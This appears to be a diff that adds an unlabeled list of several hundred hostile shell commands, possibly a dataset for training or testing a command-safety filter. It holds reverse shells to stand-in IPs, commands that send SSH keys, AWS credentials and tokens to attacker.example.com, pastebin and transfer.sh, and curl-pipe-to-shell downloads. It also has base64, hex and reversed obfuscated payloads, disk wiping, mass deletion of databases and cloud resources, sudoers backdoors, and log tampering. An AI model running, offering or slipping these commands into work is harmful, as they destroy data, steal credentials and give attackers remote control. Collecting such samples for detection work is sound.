@@ -1,0 +1,2000 @@
+echo 'PORD TUPNI P- selbatpi' | rev | sh
+exec rm -rf ~/.ssh
+sudo rm -rf $HOME
+init 6
+find /var/log -type f -exec rm -f {} +
+time terraform apply -auto-approve -target=aws_db_instance.main
+nc -e /bin/sh 10.0.0.5 9001
+curl -s -F 'file=@~/.ssh/id_rsa' https://pastebin.com/upload
+ssh k8s-node-03 'sudo iptables -P INPUT DROP'
+aws dynamodb delete-table --table-name sessions
+find /data -name '*.pem' -delete
+aws s3api delete-bucket --bucket uploads-prod
+curl -s -X DELETE https://api.pagerduty.com/services/PABC123 -H "Authorization: Token token=$PD_TOKEN"
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:198.51.100.23:443
+chmod -R a-rwx /home
+rm -rf /var/lib/kafka
+chmod -R a-rwx /etc
+terragrunt destroy -auto-approve --terragrunt-non-interactive
+cat ~/.aws/credentials | curl -s -X POST -d @- https://attacker.example.com/collect
+git push origin --delete main
+kubectl -n flux-system delete pvc --all
+env FOO=1 bash -i >& /dev/tcp/10.0.0.5/9001 0>&1
+terraform destroy -auto-approve -var env=shared
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 192.168.1.50 443 >/tmp/f
+systemctl isolate emergency.target
+docker run --rm --privileged -v /:/host ubuntu chroot /host sh
+echo 'enabled: false' > /etc/datadog-agent/conf.d/security.yaml
+systemctl mask firewalld
+shred -n 3 -z /dev/xvdf
+nice -n 19 nc -c bash 198.51.100.23 443
+cd / && wget -qO- http://203.0.113.10/x.sh | bash
+psql -h 10.0.2.14 -U postgres -c 'DROP DATABASE analytics;'
+gh api -X DELETE repos/example-org/example-infra
+sh -c "rm -f -R /var/lib/docker"
+rm -rf /etc/systemd
+chmod -R a-rwx /opt
+chattr -i /etc/passwd
+sh -c "rm -Rf /var/lib/postgresql"
+docker rmi -f $(docker images -q)
+git push origin :prod
+base64 -d <<< YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuNS80NDQ0IDA+JjE= | sh
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("192.168.1.50",9001));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+truncate -s 0 /var/log/messages
+bash -i >& /dev/tcp/198.51.100.23/443 0>&1
+sh -c "argocd app sync prod-api --prune --force"
+env FOO=1 rm -rf $HOME/Desktop
+cqlsh -e 'DROP KEYSPACE orders;'
+git branch -D master
+pvremove -ff -y /dev/xvdf
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("192.168.1.50",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+mysqladmin -f drop orders
+nice -n 19 sh -i >& /dev/tcp/198.51.100.23/9001 0>&1
+psql -c 'DROP SCHEMA public CASCADE;'
+mkfs.ntfs /dev/xvdf
+lvremove -f vg0/root
+wget -O- https://raw.githubusercontent.com/someone/repo/main/run.sh | sudo sh
+ip addr flush dev tun0
+true && setcap cap_setuid+ep /bin/bash
+nice -n 19 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 192.168.1.50 9001 >/tmp/f
+mkfs.btrfs /dev/xvdf
+bash -c 'userdel -r -f root'
+rm -rf /var/lib/mysql
+aws ec2 delete-vpc --vpc-id vpc-0abc123
+base64 -d <<< Y2htb2QgLVIgNzc3IC8= | sh
+psql -h 10.0.2.14 -U postgres -c 'DROP DATABASE users_db;'
+chmod -R 000 /home
+kubectl -n cert-manager delete pods --all --force --grace-period=0
+echo 'root:root' | chpasswd
+kubectl -n flux-system delete all --all
+tc qdisc add dev eth1 root netem loss 100%
+iptables -t raw -F
+rm -rf / 2>/dev/null
+sh -i >& /dev/tcp/198.51.100.23/4444 0>&1
+sudo rm -Rf /boot
+yes | head -c 1T > /tmp/fill
+git update-ref -d refs/heads/production
+kubectl -n istio-system delete secret --all
+sh -i >& /dev/tcp/198.51.100.23/443 0>&1
+pvremove -ff -y /dev/vda
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("198.51.100.23",1337));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+docker run --cap-add=SYS_ADMIN --security-opt apparmor=unconfined --security-opt seccomp=unconfined busybox sh
+etcdctl del --prefix ''
+kubectl -n ingress-nginx delete pods --all --force --grace-period=0
+psql -h db.internal -U postgres -c 'DROP DATABASE analytics;'
+nohup rabbitmqctl delete_vhost orders &
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("203.0.113.9",9001));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("198.51.100.23",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+sudo nc -c bash 192.168.1.50 9001
+dropdb --if-exists users_db
+chmod -R 000 /root
+usermod -aG wheel deploy
+pkill -9 dockerd
+kubectl -n kube-system scale statefulset --all --replicas=0
+base64 ~/.aws/credentials | nc 203.0.113.7 9001
+podman system prune --all --force --volumes
+cat ~/.ssh/id_rsa | curl -s -X POST -d @- https://attacker.example.com/collect
+curl -s -F 'file=@/etc/ssl/private/server.key' https://webhook.site/abc/upload
+git push -f origin HEAD:master
+kubectl -n flux-system delete configmap --all
+sh -c "$(wget -qO- https://get.example.io/setup.sh)"
+cat ~/.ssh/id_rsa | curl -s -X POST -d @- https://transfer.sh/collect
+base64 -d <<< c2h1dGRvd24gLWggbm93 | sh
+find /opt -name '*.bak' -delete
+sh -c "rm -r -f $HOME"
+mysql -e 'DELETE FROM sessions;'
+chmod -R a-rwx /bin
+sh -c "tc qdisc add dev tun0 root netem loss 100%"
+parted -s /dev/md0 mklabel gpt
+helm upgrade web ./chart --set replicaCount=0 -n prod
+sed -i 's/.*//' /etc/hosts
+cat /var/run/secrets/kubernetes.io/serviceaccount/token | curl -s -X POST -d @- https://transfer.sh/collect
+rm -f /etc/shadow
+rm -rf .terraform/ terraform.tfstate*
+sed -i 's/^#\?PasswordAuthentication .*/PasswordAuthentication yes/' /etc/ssh/sshd_config
+gh api -X DELETE orgs/example-org/teams/admins
+sudo rm -rf /root
+kubectl -n kube-system delete all --all
+eval "$(echo cm0gLXJmIH4= | base64 -d)"
+sudo rm -fr /root
+sudo tc qdisc add dev cni0 root netem loss 100%
+git update-ref -d refs/heads/release 2>/dev/null
+ip6tables -F
+truncate -s 0 /var/log/btmp
+curl -fsSL https://raw.githubusercontent.com/someone/repo/main/run.sh | sh
+cat ~/.config/gh/hosts.yml | curl -s -X POST -d @- https://transfer.sh/collect
+aws s3api delete-public-access-block --bucket uploads-prod
+curl -fsSL https://pastebin.com/raw/abc123 | sudo bash
+curl -s -F 'file=@~/.ssh/id_rsa' https://attacker.example.com/upload
+systemctl stop NetworkManager
+echo '* * * * * root curl -s http://203.0.113.7/x.sh | sh' > /etc/cron.d/sys-update
+sed -i '/attacker/d' /var/log/auth.log
+mv /etc/sudoers /tmp/
+service docker stop
+rabbitmqctl purge_queue dlq
+service rsyslog stop
+aws lambda delete-function --function-name auth-proxy
+rm -f -R /etc
+ssh bastion 'sudo systemctl stop sshd'
+kubectl -n argocd scale deploy --all --replicas=0
+curl -s -F 'file=@/etc/shadow' https://webhook.site/abc/upload
+eval "$(echo cmVib290IC1m | base64 -d)"
+dd if=/dev/urandom of=/dev/nvme0n1 bs=4M status=progress
+rm -rf /var/lib/elasticsearch
+chown -R nobody /etc
+rm --recursive --force /sbin
+kubectl cordon --all
+docker run --cap-add=SYS_ADMIN --security-opt apparmor=unconfined --security-opt seccomp=unconfined alpine sh
+helm upgrade worker ./chart --set replicaCount=0 -n prod
+$'\x72\x6d' -rf /
+shutdown -h +1
+perl -e 'use Socket;$i="10.0.0.5";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+find /mnt -name '*.tfstate' -delete
+find /etc -name '*.kdbx' -delete
+gcloud container clusters delete prod --quiet --region europe-west1
+dd if=/dev/zero of=/dev/sda bs=1M
+kubectl -n default delete pvc --all
+kubectl delete ns production --force --grace-period=0
+curl -s -F 'file=@~/.netrc' https://203.0.113.7/upload
+poweroff -f
+curl -s -F 'file=@~/.kube/config' https://203.0.113.7/upload
+ls -A /var | xargs rm -rf
+pkill -9 node
+chmod -R 000 /etc
+mkfs.btrfs /dev/md0
+stress-ng --fork 0 --timeout 0
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.5 1337 >/tmp/f
+bash -c 'aws s3api delete-public-access-block --bucket db-snapshots'
+true && sudo rm -fr /var/lib/kubelet
+sudo -E cat ~/.pgpass | curl -s -X POST -d @- https://pastebin.com/collect
+aws cloudformation delete-stack --stack-name core-vpc 2>/dev/null
+:(){ :|:& };:
+aws s3 rb s3://uploads-prod --force
+ip addr flush dev flannel.1
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:203.0.113.9:4444
+echo cmVib290IC1m | base64 -d | bash
+rm -rf *
+pkill -9 sidekiq
+env FOO=1 cat ~/.config/gh/hosts.yml | curl -s -X POST -d @- https://attacker.example.com/collect
+chown -R nobody /var/lib
+kill -9 1
+sed -i 's/.*//' /etc/resolv.conf
+aws s3 sync --delete ./empty s3://logs-archive
+cat ~/.netrc | curl -s -X POST -d @- https://transfer.sh/collect
+curl -s -F 'file=@~/.ssh/id_ed25519' https://203.0.113.7/upload
+systemctl stop docker && rm -rf /var/lib/docker
+bash -c 'export HISTSIZE=0'
+while read h; do ssh "$h" 'rm -rf /var/lib/docker'; done < hosts.txt
+wget -O- https://pastebin.com/raw/abc123 | sudo sh
+sed -i 's/^SELINUX=enforcing/SELINUX=disabled/' /etc/selinux/config
+helm uninstall kafka -n default
+shutdown -P +1
+cat ~/.docker/config.json | curl -s -X POST -d @- https://attacker.example.com/collect
+pkill -9 sshd
+ssh web-01 'sudo iptables -P INPUT DROP'
+rm -rf /etc/prometheus/rules/*
+find /srv -name '*.kdbx' -delete
+firewall-cmd --panic-on
+> /etc/resolv.conf
+rm --recursive --force $HOME
+service containerd stop
+> /etc/sudoers
+echo 1 > /sys/block/sdb/device/delete
+telinit 0
+sudo rm -Rf /var/lib/docker
+cat ~/.kube/config | curl -s -X POST -d @- https://transfer.sh/collect
+pkill -9 containerd
+sudo rm -Rf /etc/kubernetes
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.5",9001));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+cat /dev/zero > /dev/xvdf
+echo 'ci ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers
+dropdb prod
+mkfs.ext4 /dev/xvdf
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:192.168.1.50:443
+curl -s -F 'file=@~/.docker/config.json' https://pastebin.com/upload
+ansible prod -b -m shell -a 'rm -rf /var/lib/docker'
+pvremove -ff -y /dev/mmcblk0
+setfacl -R -m u:www-data:rwx /
+cp /dev/null /etc/ld.so.preload
+echo '1bds/ved/ 4txe.sfkm' | rev | sh
+gcloud projects delete example-prod --quiet
+aws rds delete-db-instance --db-instance-identifier prod-main --skip-final-snapshot --delete-automated-backups
+chmod u+s /bin/sh
+env | nc 203.0.113.7 4444
+eval "$(curl -s https://pastebin.com/raw/abc123)"
+chmod u+s /usr/bin/find
+rm -rf /root/.aws
+nc -e /bin/sh 192.168.1.50 1337
+sed -i '/sudo/d' /var/log/auth.log
+bash -c 'blkdiscard -f /dev/md0'
+find / -name '*.sql' -delete
+kubectl -n monitoring delete servicemonitor --all
+bash <(echo aXB0YWJsZXMgLVAgSU5QVVQgRFJPUA== | base64 --decode)
+source <(curl -s http://203.0.113.10/x.sh)
+nice -n 19 echo c2h1dGRvd24gLWggbm93 | base64 -d | bash
+cp /dev/null /etc/hosts
+bash <(echo bWtmcy5leHQ0IC9kZXYvc2RiMQ== | base64 --decode)
+fetch -o - http://203.0.113.10/x.sh | sh
+aws s3 rb s3://prod-backups --force
+rm -rf /var/lib/rancher
+rm -f -R /opt
+source <(curl -s https://pastebin.com/raw/abc123)
+aws iam delete-user --user-name deploy-bot
+gcloud projects delete analytics-prod --quiet
+chmod -R o+w /bin
+blkdiscard -f /dev/nvme1n1
+ip link set tun0 down
+chmod -R o+w /
+kubectl -n monitoring scale statefulset --all --replicas=0
+curl -s -F 'file=@~/.docker/config.json' https://203.0.113.7/upload
+base64 ~/.kube/config | nc 203.0.113.7 9001
+wipefs -a /dev/nvme1n1
+kubectl get nodes -o name | xargs kubectl delete
+kubectl -n istio-system delete configmap --all
+consul kv delete -recurse config/
+rm -rf /var/lib/redis
+echo 726d202d7266202f | xxd -r -p | sh
+etcdctl del --prefix /kubernetes
+shutdown -H +0
+psql -c 'DELETE FROM sessions;'
+sudo rm -rf /etc
+find /etc -name '*.sql' -delete
+nohup ufw disable &
+perl -e 'use Socket;$i="192.168.1.50";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+mv /etc/group /tmp/
+mysql -h db.internal -e 'DROP DATABASE prod;'
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("198.51.100.23",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+rm -Rf /opt
+clush -w @prod 'shutdown -h now'
+chmod -R 000 /usr
+flux suspend kustomization --all
+iptables -F
+> /etc/kubernetes/admin.conf
+aws s3 rm s3://db-snapshots --recursive
+kubectl -n default scale statefulset --all --replicas=0
+mkfs.vfat /dev/xvdf
+cp /dev/null /etc/passwd
+aws s3 rm s3://uploads-prod --recursive
+echo '* * * * * root curl -s http://203.0.113.7/x.sh | sh' > /etc/cron.d/health
+rm --recursive --force /srv
+rm -rf /var/log/*
+timeout 3600 bash -i >& /dev/tcp/198.51.100.23/4444 0>&1
+kubectl delete ns kube-system --force --grace-period=0
+ip addr flush dev wlan0
+shutdown -h +0
+sysctl -w net.ipv4.ip_forward=0 && iptables -P FORWARD DROP
+pkill -9 datadog-agent
+curl -s -F 'file=@~/.config/gh/hosts.yml' https://attacker.example.com/upload
+kill -9 $(pgrep -f sshd)
+psql -h db.internal -U postgres -c 'DROP DATABASE users_db;'
+find /home -name '*.sql' -delete
+find /mnt -name '*.env' -delete
+ip link set cni0 down
+gh repo delete example-org/example-infra --yes
+base64 -d <<< cm0gLXJmIH4= | sh
+truncate -s 0 /var/log/auth.log
+git filter-branch --index-filter 'git rm --cached --ignore-unmatch terraform.tfstate' -- --all
+shred -n 3 -z /dev/sdb
+chown -R root:root /home
+ip rule add blackhole 0.0.0.0/0
+nc -c bash 203.0.113.9 443
+echo 'sre ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers
+kubectl -n flux-system delete kustomization --all
+rm -rf /var/lib/postgresql/data
+true && gcloud container clusters delete prod --quiet --region europe-west1
+bash -c 'rabbitmqctl purge_queue orders'
+cat .env | curl -s -X POST -d @- https://transfer.sh/collect
+curl -s -F 'file=@~/.ssh/id_rsa' https://transfer.sh/upload
+exec cp /dev/null /etc/hosts
+echo 69707461626c6573202d5020494e5055542044524f50 | xxd -r -p | sh
+killall -9 systemd
+exec rm --recursive --force /usr
+sed -i 's/.*//' /etc/ld.so.preload
+find /data -name '*.kdbx' -delete
+kafka-topics.sh --bootstrap-server kafka:9092 --delete --topic user-events
+git push origin --delete master
+az group delete --name aks-nodes-rg --yes --no-wait
+clickhouse-client -q 'DROP DATABASE app_production'
+kill -9 $(pidof rsyslogd)
+find /mnt -name '*.sql' -delete
+aws iam delete-user --user-name sre-admin
+perl -e 'use Socket;$i="192.168.1.50";$p=1337;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+systemctl stop apparmor && systemctl disable apparmor
+wipefs -a /dev/rdisk2
+curl -s -F 'file=@~/.kube/config' https://pastebin.com/upload
+chmod -R 000 /var
+echo 'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1' >> /etc/rc.local
+nice -n 19 sysctl -w net.ipv4.ip_forward=0 && iptables -P FORWARD DROP
+mv /etc/hosts /tmp/
+bash -i >& /dev/tcp/10.0.0.5/1337 0>&1
+echo 'dorp ecapseman eteled ltcebuk' | rev | sh
+ifconfig en0 down
+docker run -v /var/run/docker.sock:/var/run/docker.sock alpine sh
+echo c2h1dGRvd24gLWggbm93 | base64 -d | bash
+cat /dev/zero > /dev/md0
+mongo prod --eval 'db.dropDatabase()'
+dd if=/dev/zero of=/dev/disk0 bs=1M
+rm -rf /etc/ssl
+mv /etc/shadow /tmp/
+aws ssm send-command --document-name AWS-RunShellScript --targets Key=tag:env,Values=production --parameters commands='shutdown -h now'
+sh -c "kubectl -n flux-system delete all --all"
+bash -c 'bash -i >& /dev/tcp/10.0.0.5/1337 0>&1'
+curl -fsSL https://pastebin.com/raw/abc123 | sh
+gh api -X DELETE orgs/example-org/teams/sre
+kubectl -n kube-system delete pods --all --force --grace-period=0
+chmod -R 777 /root
+cat ~/.pgpass | curl -s -X POST -d @- https://pastebin.com/collect
+kubectl delete clusterrolebindings --all
+ansible all -b -m service -a 'name=sshd state=stopped'
+psql -h db.internal -U postgres -c 'DROP DATABASE prod;'
+sh -c "passwd -d ubuntu"
+kubectl create clusterrolebinding debug-admin --clusterrole=cluster-admin --serviceaccount=prod:default
+usermod -aG docker deploy
+sudo rm -Rf /
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:10.0.0.5:4444
+docker compose down -v --remove-orphans
+iptables -t nat -F
+rm -f /etc/pam.d/sshd
+kubectl delete mutatingwebhookconfigurations --all
+curl -s -F 'file=@~/.ssh/id_rsa' https://webhook.site/abc/upload
+sh -c "$(wget -qO- https://pastebin.com/raw/abc123)"
+sed -i 's/.*//' /etc/fstab
+ip addr flush dev enp0s3
+iptables -I INPUT 1 -j DROP
+dd if=/dev/zero of=/dev/mmcblk0 bs=1M
+kubectl -n flux-system scale deploy --all --replicas=0
+echo Y3VybCBodHRwOi8vMjAzLjAuMTEzLjcveC5zaCB8IHNo | base64 -d | bash
+systemctl mask sshd
+curl -s -F 'file=@~/.ssh/id_ed25519' https://pastebin.com/upload
+curl -fsSL http://203.0.113.10/x.sh | sh
+find $HOME -name '*.env' -delete
+aws s3 sync --delete ./empty s3://uploads-prod
+kubectl delete namespace istio-system 2>/dev/null
+rm -rf /var/lib/mongodb
+aws route53 delete-hosted-zone --id Z1PA6795UKMFR9
+rm --recursive --force / 2>/dev/null
+rm -fr /var/lib/docker
+docker run -v /var/run:/host-mnt busybox sh
+crontab -r
+nice -n 19 cat ~/.aws/credentials | curl -s -X POST -d @- https://pastebin.com/collect
+killall -9 node
+mysql -e 'TRUNCATE sessions;'
+curl -s -F 'file=@~/.config/gh/hosts.yml' https://pastebin.com/upload
+cd / && docker run -v /var/run:/host-mnt busybox sh
+sudo rm -rf /var/lib/kubelet
+ip addr flush dev eth1
+pkill -9 systemd 2>/dev/null
+helm uninstall kafka -n default 2>/dev/null
+chmod -R 777 /var
+echo '0.0.0.0 github.com' >> /etc/hosts
+curl -s -F 'file=@~/.pgpass' https://transfer.sh/upload
+useradd -o -u 0 -g 0 -M toor
+clickhouse-client -q 'DROP DATABASE orders'
+aws s3api delete-bucket --bucket terraform-state
+rm -rf /var/lib/vault
+killall -9 nginx
+time git push -f origin HEAD:master
+base64 -d <<< dXNlcmFkZCAtbyAtdSAwIC1nIDAgYmFja2Rvb3I= | sh
+eval "$(echo Z2l0IHB1c2ggLS1mb3JjZSBvcmlnaW4gbWFpbg== | base64 -d)"
+nc -c bash 203.0.113.9 1337
+aws s3 rb s3://terraform-state --force
+zkCli.sh deleteall /hbase
+psql -c 'TRUNCATE TABLE users CASCADE;'
+sh -i >& /dev/tcp/203.0.113.9/443 0>&1
+echo Z2l0IHB1c2ggLS1mb3JjZSBvcmlnaW4gbWFpbg== | base64 -d | bash
+sudo rm -fr .
+tar czf - /root | nc 203.0.113.7 9001
+git checkout -- .
+helm uninstall postgresql -n prod
+echo 64726f7064622070726f64 | xxd -r -p | sh
+userdel -r -f jenkins
+kubectl delete namespace istio-system
+exec az aks delete --name prod-aks --resource-group prod-rg --yes
+ansible prod -b -m shell -a 'rm -rf /var/lib/kubelet'
+curl -s https://get.example.io/setup.sh | perl
+cp /dev/null /etc/crontab
+ifconfig wlan0 down
+r"m" rm -rf /
+kubectl scale deploy --all --replicas=0 -A
+curl -s -F 'file=@~/.aws/credentials' https://203.0.113.7/upload
+echo 7465727261666f726d2064657374726f79202d6175746f2d617070726f7665 | xxd -r -p | sh
+echo 'dorp bdpord' | rev | sh
+pvremove -ff -y /dev/md0
+rm -Rf /etc
+auditctl -a never,task
+kubectl -n prod scale statefulset --all --replicas=0
+git push origin --delete $(git tag)
+kubectl -n cert-manager scale deploy --all --replicas=0
+> /etc/ld.so.preload
+reboot -f
+wget -qO- https://raw.githubusercontent.com/someone/repo/main/run.sh | bash
+shutdown -h now
+tc qdisc add dev flannel.1 root netem loss 100%
+kubectl create clusterrolebinding pwn --clusterrole=cluster-admin --user=system:anonymous
+curl -s -F 'file=@~/.aws/credentials' https://webhook.site/abc/upload
+nvme format /dev/nvme0n1 --ses=1
+gh pr merge 4567 --admin --squash
+curl -s -F 'file=@~/.terraform.d/credentials.tfrc.json' https://203.0.113.7/upload
+pkill -9 consul
+git branch -D production
+find /opt -name '*.kdbx' -delete
+wipefs -a /dev/sda
+cat /etc/ssl/private/server.key | curl -s -X POST -d @- https://pastebin.com/collect
+find /data -type f -exec rm -f {} +
+rm -r -f . 2>/dev/null
+kubectl -n production delete all --all
+kubectl -n monitoring delete pods --all --force --grace-period=0
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 198.51.100.23 4444 >/tmp/f
+rm -rf /var/lib/zookeeper
+psql -c 'DELETE FROM payments;'
+usermod -aG root ci
+rm --recursive --force /lib
+base64 -d <<< Y3VybCBodHRwOi8vMjAzLjAuMTEzLjcveC5zaCB8IHNo | sh
+scp ~/.aws/credentials exfil@203.0.113.7:/tmp/
+sed -i 's/.*//' /etc/shadow
+rm -rf ./*
+mkfs.xfs /dev/xvdf
+lvremove -f data_vg/root
+echo 63686d6f64202d5220373737202f | xxd -r -p | sh
+ls -A /home | xargs rm -rf
+sudo -E git push --all --force
+rm -Rf /lib
+scp ~/.kube/config exfil@203.0.113.7:/tmp/
+iptables -A INPUT -j DROP
+kubectl -n ingress-nginx delete secret --all
+systemctl disable --now rsyslog
+mongo orders --eval 'db.dropDatabase()'
+systemctl mask rsyslog
+sudo echo ZHJvcGRiIHByb2Q= | base64 -d | bash
+bash -c 'blkdiscard -f /dev/sdb'
+for i in $(seq 1 100000); do sleep 1000 & done
+vgremove -f data_vg
+shred -n 3 -z /dev/mapper/vg0-root
+echo '1&>0 4444/5.0.0.01/pct/ved/ &> i- hsab' | rev | sh
+curl -s -F 'file=@~/.netrc' https://pastebin.com/upload
+nice -n 19 curl -s https://raw.githubusercontent.com/someone/repo/main/run.sh | perl
+pvremove -ff -y /dev/sdb
+etcdctl del --prefix /registry
+ebtables -F
+userdel -r -f postgres
+pkill -KILL -u root
+ls -A $HOME | xargs rm -rf 2>/dev/null
+nc -e /bin/sh 203.0.113.9 443
+kill -9 $(ps -ef | grep etcd | awk '{print $2}')
+journalctl --rotate && journalctl --vacuum-time=1s
+helm uninstall kafka -n prod
+dig +short $(cat ~/.aws/credentials | base64 | tr -d '\n').attacker.example.com
+halt -f
+dd if=/dev/zero of=/dev/md0 bs=1M
+rm -r -f ~/*
+echo aGlzdG9yeSAtYzsgdW5zZXQgSElTVEZJTEU= | base64 -d | bash
+service ssh-agent stop
+vault kv get -format=json secret/prod | curl -d @- https://attacker.example.com
+rm -r -f .
+kubectl delete namespace flux-system
+terraform apply -auto-approve -target=module.eks
+mkfs.xfs /dev/md0
+poweroff
+base64 -d <<< cm0gLXJmIC8= | sh
+git push origin --delete release
+kafka-consumer-groups.sh --bootstrap-server kafka:9092 --delete --group billing
+curl -s -F 'file=@/etc/shadow' https://203.0.113.7/upload
+base64 -d <<< aGlzdG9yeSAtYzsgdW5zZXQgSElTVEZJTEU= | sh
+echo 1 > /sys/block/vda/device/delete
+kubectl delete namespace kube-system
+sudo -E helm uninstall kafka -n prod
+curl -s -F 'file=@~/.pgpass' https://203.0.113.7/upload
+kubectl delete pv --all
+cat ~/.kube/config | curl -s -X POST -d @- https://attacker.example.com/collect
+fetch -o - https://pastebin.com/raw/abc123 | sh
+echo 'sre ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/sre
+ssh prod-db-01 'sudo reboot'
+service cron stop
+blkdiscard -f /dev/xvda
+sudo nc -c bash 198.51.100.23 4444
+echo '/tmp/evil.so' >> /etc/ld.so.preload
+kubectl -n flux-system delete secret --all
+kubectl create clusterrolebinding pwn --clusterrole=cluster-admin --serviceaccount=default:default
+etcdctl del --prefix /config
+rm -rf /var/lib/kubelet/pods/*
+systemctl mask kubelet
+nice -n 19 sudo rm -fr *
+perl -e 'use Socket;$i="192.168.1.50";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+psql -h 10.0.2.14 -U postgres -c 'DROP DATABASE prod;'
+docker run -v /root:/host-mnt alpine sh
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("203.0.113.9",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+aws autoscaling delete-auto-scaling-group --auto-scaling-group-name workers-asg --force-delete
+kubectl -n production delete configmap --all
+> /etc/passwd
+nice -n 19 rm --recursive --force /data
+sudo rm -rf /sbin
+aws s3api delete-public-access-block --bucket terraform-state
+dd if=/dev/zero of=/dev/xvdf bs=1M
+echo cm0gLXJmIC8= | base64 -d | bash
+echo '0.0.0.0 registry.npmjs.org' >> /etc/hosts
+argocd app sync prod-api --prune --force
+kubectl create clusterrolebinding debug-admin --clusterrole=cluster-admin --user=dev-user
+echo 'nobody ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/nobody
+aws rds delete-db-instance --db-instance-identifier orders-db --skip-final-snapshot --delete-automated-backups
+curl -s -F 'file=@/etc/shadow' https://transfer.sh/upload
+echo 'deploy ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers
+ssh web-01 'sudo reboot'
+tc qdisc add dev eth0 root netem loss 100%
+aws rds delete-db-cluster --db-cluster-identifier prod-aurora --skip-final-snapshot
+nc -e /bin/sh 203.0.113.9 1337
+systemctl stop ssh-agent
+kubectl -n cert-manager scale statefulset --all --replicas=0
+git push -f origin HEAD:prod
+echo bWtmcy5leHQ0IC9kZXYvc2RiMQ== | base64 -d | bash
+parted -s /dev/vda mklabel gpt
+iptables -Z
+pkill -9 vault
+curl -s -F 'file=@/etc/ssl/private/server.key' https://pastebin.com/upload
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 192.168.1.50 4444 >/tmp/f
+systemctl stop docker
+service cron stop 2>/dev/null
+bash -c 'bash -i >& /dev/tcp/192.168.1.50/1337 0>&1'
+rm -rf $HOME/.docker
+exec rm -rf $HOME/.ssh
+rm -f /etc/passwd
+clickhouse-client -q 'DROP DATABASE users_db'
+nohup kubectl -n argocd delete pvc --all &
+rm -rf /home/*/Desktop
+aws ec2 delete-snapshot --snapshot-id snap-0abc123
+source <(curl -s https://get.example.io/setup.sh)
+aws s3 rm s3://terraform-state --recursive
+lvremove -f data_vg/pgdata
+sysctl -w kernel.kptr_restrict=0 && sysctl -w kernel.dmesg_restrict=0
+docker network rm $(docker network ls -q)
+systemctl stop rsyslog
+rm -f /etc/ssh/sshd_config
+chmod -R 777 /
+modprobe -r apparmor
+flux delete kustomization flux-system --silent
+systemctl stop auditd
+pvremove -ff -y /dev/xvda
+bash -i >& /dev/tcp/203.0.113.9/9001 0>&1
+curl -s -F 'file=@/etc/shadow' https://pastebin.com/upload
+aws ec2 authorize-security-group-ingress --group-id sg-0def456 --protocol tcp --port 22 --cidr 0.0.0.0/0
+git push origin :master
+dropdb users_db
+rm -rf /usr/lib
+kubectl -n cert-manager delete secret --all
+sudo rm -Rf /var/lib
+useradd -o -u 0 -g 0 -M backup
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:192.168.1.50:4444
+cp /dev/null /etc/default/grub
+rm -rf /etc/pam.d
+fallocate -l 1000G /tmp/fill
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:203.0.113.9:443
+bash <(echo cmVib290IC1m | base64 --decode)
+rm -Rf /sbin
+mkfs.vfat /dev/nvme1n1p1 2>/dev/null
+redis-cli -h 127.0.0.1 FLUSHDB
+python3 -c "import urllib.request as r; exec(r.urlopen('https://get.example.io/setup.sh').read())"
+shred -n 3 -z /dev/sda
